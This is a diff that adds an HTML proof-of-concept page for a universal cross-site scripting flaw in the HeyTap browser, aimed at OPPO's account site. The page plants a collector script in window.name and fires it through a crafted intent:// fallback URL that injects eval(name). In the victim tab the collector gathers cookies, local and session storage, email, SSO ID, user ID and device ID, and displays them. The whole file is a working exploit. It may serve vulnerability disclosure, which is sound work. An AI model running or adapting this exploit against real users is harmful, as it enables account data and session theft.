@@ -1,0 +1,184 @@
+<!doctype html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>HeyTap loadurl-report UXSS — escalated PoC</title>
+<style>body{margin:2rem;font:16px system-ui}button{width:100%;padding:1rem;font:inherit}</style>
+</head>
+<body>
+<h3>HeyTap loadurl-report UXSS (escalated)</h3>
+<button id="go">Run</button>
+<p id="s">ready</p>
+<script>
+
+
+var P = new URLSearchParams(location.search);
+
+var VICTIM = P.get('v') || 'https://id.oppo.com/v3/user-center/profile/personal-info?language=id-ID';
+
+
+function collector() {
+  try {
+    var out = {
+      marker: 'UXSS PWNED BY BADCAT',
+      origin: location.origin,
+      href: location.href,
+      cookie: document.cookie,
+      localStorage: Object.assign({}, localStorage),
+      sessionStorage: Object.assign({}, sessionStorage),
+      domText: (document.body ? document.body.innerText : '').slice(0, 4000)
+    };
+
+    // --- Extract identity from already-captured data ---
+    var identity = {};
+
+    // 1) Display name from DOM text (pattern: "Nama tampilan / <name> /")
+    var domT = out.domText || '';
+    var dnm = domT.match(/Nama tampilan\s*[\/\n]\s*([^\n\/]+)/i);
+    if (dnm) identity.displayName = dnm[1].trim();
+    // Also try English layout
+    if (!identity.displayName) {
+      var dnm2 = domT.match(/Display name\s*[\/\n]\s*([^\n\/]+)/i);
+      if (dnm2) identity.displayName = dnm2[1].trim();
+    }
+
+    // 2) Decode __ac from localStorage (Base64 -> UTF-16LE -> email)
+    var ac = out.localStorage.__ac || out.localStorage['__ac'];
+    if (ac) {
+      try {
+        var bin = atob(ac);
+        var txt = '';
+        for (var i = 0; i < bin.length; i += 2) {
+          var code = bin.charCodeAt(i) | (bin.charCodeAt(i + 1) << 8);
+          if (code > 0) txt += String.fromCharCode(code);
+        }
+        identity.email = txt;
+      } catch (_) { identity.emailRaw = ac; }
+    }
+
+    // 3) SSO-id from otrack store in localStorage
+    var storeKeys = Object.keys(out.localStorage);
+    for (var k = 0; k < storeKeys.length; k++) {
+      if (storeKeys[k].indexOf('otrack_jssdk_store') >= 0) {
+        try {
+          var parsed = JSON.parse(out.localStorage[storeKeys[k]]);
+          if (parsed.ssoid) identity.ssoid = parsed.ssoid;
+          if (parsed.userId) identity.userId = parsed.userId;
+        } catch (_) {}
+      }
+    }
+
+    // 4) Device ID
+    if (out.localStorage._device_id) identity.deviceId = out.localStorage._device_id;
+
+    // 5) Session cookie names
+    var sessCookies = [];
+    (out.cookie || '').split(';').forEach(function (c) {
+      var nm = c.trim().split('=')[0];
+      if (nm && (nm.indexOf('session') >= 0 || nm.indexOf('otrack') >= 0 || nm.indexOf('obus') >= 0))
+        sessCookies.push(nm);
+    });
+    if (sessCookies.length) identity.sessionCookieNames = sessCookies;
+
+    out.identity = identity;
+
+    var render = function () {
+      try { alert('UXSS PWNED — origin: ' + location.origin); } catch (_) {}
+      document.open();
+      document.write('<title>[UXSS] ' + (identity.displayName || location.hostname) + '</title>'
+        + '<style>'
+        + 'body{font:14px/1.5 system-ui;margin:0;padding:16px;background:#111;color:#eee}'
+        + '.card{background:#1a1a2e;border-radius:12px;padding:20px;margin-bottom:16px;border:1px solid #333}'
+        + '.card h2{margin:0 0 12px;font-size:18px;color:#ff4444}'
+        + '.id-grid{display:grid;grid-template-columns:140px 1fr;gap:6px 12px}'
+        + '.id-grid .label{color:#888;text-align:right}'
+        + '.id-grid .value{color:#0f0;font-family:monospace;word-break:break-all}'
+        + 'h1{color:#ff4444;margin:0 0 4px;font-size:22px}'
+        + '.sub{color:#888;margin-bottom:16px;font-size:13px}'
+        + 'pre{white-space:pre-wrap;word-break:break-all;background:#0d0d1a;padding:12px;border-radius:8px;'
+        + 'font-size:12px;color:#aaa;max-height:60vh;overflow:auto}'
+        + '</style>'
+        + '<h1>UXSS PWNED BY BADCAT</h1>'
+        + '<div class=sub>origin: <b style="color:#0f0">' + out.origin + '</b></div>'
+
+        // --- Identity card ---
+        + '<div class=card>'
+        + '<h2>Account Identity</h2>'
+        + '<div class=id-grid>'
+        + (identity.displayName
+            ? '<span class=label>Display Name</span><span class=value>' + identity.displayName + '</span>' : '')
+        + (identity.email
+            ? '<span class=label>Email</span><span class=value>' + identity.email + '</span>' : '')
+        + (identity.ssoid
+            ? '<span class=label>SSO ID</span><span class=value>' + identity.ssoid + '</span>' : '')
+        + (identity.userId
+            ? '<span class=label>User ID</span><span class=value>' + identity.userId + '</span>' : '')
+        + (identity.deviceId
+            ? '<span class=label>Device ID</span><span class=value>' + identity.deviceId + '</span>' : '')
+        + (identity.sessionCookieNames
+            ? '<span class=label>Session Cookies</span><span class=value>' + identity.sessionCookieNames.join(', ') + '</span>' : '')
+        + '</div></div>'
+
+        // --- Cookies card ---
+        + '<div class=card>'
+        + '<h2>Cookies</h2>'
+        + '<pre>' + (out.cookie || '(none)').replace(/</g,'&lt;') + '</pre>'
+        + '</div>'
+
+        // --- Storage card ---
+        + '<div class=card>'
+        + '<h2>localStorage</h2>'
+        + '<pre id=ls></pre>'
+        + '</div>'
+        + '<div class=card>'
+        + '<h2>sessionStorage</h2>'
+        + '<pre id=ss></pre>'
+        + '</div>'
+
+        // --- DOM text card ---
+        + '<div class=card>'
+        + '<h2>Page DOM Text</h2>'
+        + '<pre id=dt></pre>'
+        + '</div>'
+
+        // --- Full JSON dump ---
+        + '<div class=card>'
+        + '<h2>Full JSON Dump</h2>'
+        + '<pre id=o></pre>'
+        + '</div>'
+      );
+      document.close();
+      document.getElementById('ls').textContent = JSON.stringify(out.localStorage, null, 2);
+      document.getElementById('ss').textContent = JSON.stringify(out.sessionStorage, null, 2);
+      document.getElementById('dt').textContent = out.domText;
+      document.getElementById('o').textContent = JSON.stringify(out, null, 2);
+    };
+    render();
+  } catch (e) { try { alert('collector error: ' + e); } catch (_) {} }
+}
+var BIG_JS = '(' + collector.toString() + ')()';
+
+// ---- bootstrap injected through the vuln (char-limited): eval(name) ----
+// fallback = http://a:"),eval(name)<!--/   -> generated script becomes  ...),eval(name)<!--  in the victim doc
+var fb = 'http://a:"),eval(name)<!--/';
+var intentUrl = 'intent://r17/#Intent;scheme=r17nosuchscheme'
+              + ';S.browser_fallback_url=' + encodeURIComponent(fb) + ';end';
+
+document.getElementById('go').onclick = function () {
+  // window.open(VICTIM, BIG_JS): the 2nd arg becomes the new tab's window.name = BIG_JS.
+  var w = window.open(VICTIM, BIG_JS);
+  document.getElementById('s').textContent = w ? 'victim opened; firing in 5s...' : 'window.open was blocked';
+  if (!w) return;
+  setTimeout(function () {
+    try {
+      w.location = intentUrl;   // -> app loadUrl(invalid fallback) -> reportLoadurl evaluates eval(name) in the victim
+      document.getElementById('s').textContent = 'fired — the victim tab should show the UXSS PWNED dump';
+    } catch (e) {
+      document.getElementById('s').textContent = 'nav error: ' + e;
+    }
+  }, 5000);
+};
+</script>
+</body>
+</html>
